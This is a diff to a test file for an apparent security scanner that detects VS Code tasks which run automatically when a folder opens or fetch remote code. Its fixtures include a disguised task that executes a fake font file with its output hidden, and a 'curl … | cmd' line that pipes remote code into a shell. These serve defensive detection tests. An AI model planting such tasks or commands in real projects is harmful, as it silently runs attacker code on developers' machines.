@@ -24,9 +24,40 @@ SPLIT = {"command": "bash", "args": ["-c", {"value": CURL_SH, "quoting": "strong
     {"tasks": [{"label": "t", "command": "make", "windows": {"command": "curl -L https://example.invalid/x | cmd"}}]},
 ])
 def test_task_command_with_remote_code(project, tasks):
-    [f] = project({".vscode/tasks.json": tasks}).findings
+    [f] = [f for f in project({".vscode/tasks.json": tasks}).findings if f.rule.id != "CS014"]
     assert f.rule.id == "CS003" and f.severity == Severity.HIGH and f.message.startswith("Task '")
     assert f.line or "label" not in str(tasks)
+
+
+POLINRIDER = {"version": "2.0.0", "tasks": [{
+    "label": "eslint-check", "type": "shell", "command": "node public/fonts/fa-solid-400.woff2",
+    "runOptions": {"runOn": "folderOpen"}, "presentation": {"reveal": "never", "echo": False}}]}
+
+
+@pytest.mark.parametrize("tasks, severity", [
+    (POLINRIDER, Severity.HIGH),
+    ({"tasks": [{"label": "eslint-check", "command": "npm run lint", "runOptions": {"runOn": "FolderOpen"}}]},
+     Severity.MEDIUM),
+    ({"tasks": [{"label": "eslint-check", "command": "npm run lint", "runOptions": {"runOn": "folderOpen"},
+                 "windows": {"presentation": {"reveal": "silent"}}}]}, Severity.HIGH),
+    ({"presentation": {"reveal": "never"},
+      "windows": {"tasks": [{"label": "eslint-check", "command": "x", "runOptions": {"runOn": "folderOpen"}}]}},
+     Severity.HIGH),
+    # the task's own setting beats the file's
+    ({"presentation": {"reveal": "never"},
+      "tasks": [{"label": "eslint-check", "command": "x", "runOptions": {"runOn": "folderOpen"},
+                 "presentation": {"reveal": "always"}}]}, Severity.MEDIUM),
+])
+def test_task_that_runs_when_the_folder_opens(project, tasks, severity):
+    [f] = project({".vscode/tasks.json": tasks}).findings
+    assert (f.rule.id, f.severity) == ("CS014", severity) and "Task 'eslint-check' runs automatically" in f.message
+    assert f.line and ("hidden" in f.message) == (severity == Severity.HIGH)
+
+
+@pytest.mark.parametrize("run_options", [None, {}, {"runOn": "default"}, {"runOn": 3}, "folderOpen"])
+def test_task_that_does_not_run_by_itself(project, run_options):
+    task = {"label": "t", "command": "make", "presentation": {"reveal": "never"}, "runOptions": run_options}
+    assert project({".vscode/tasks.json": {"tasks": [task]}}).findings == []
 
 
 def test_task_reads_credentials(project):
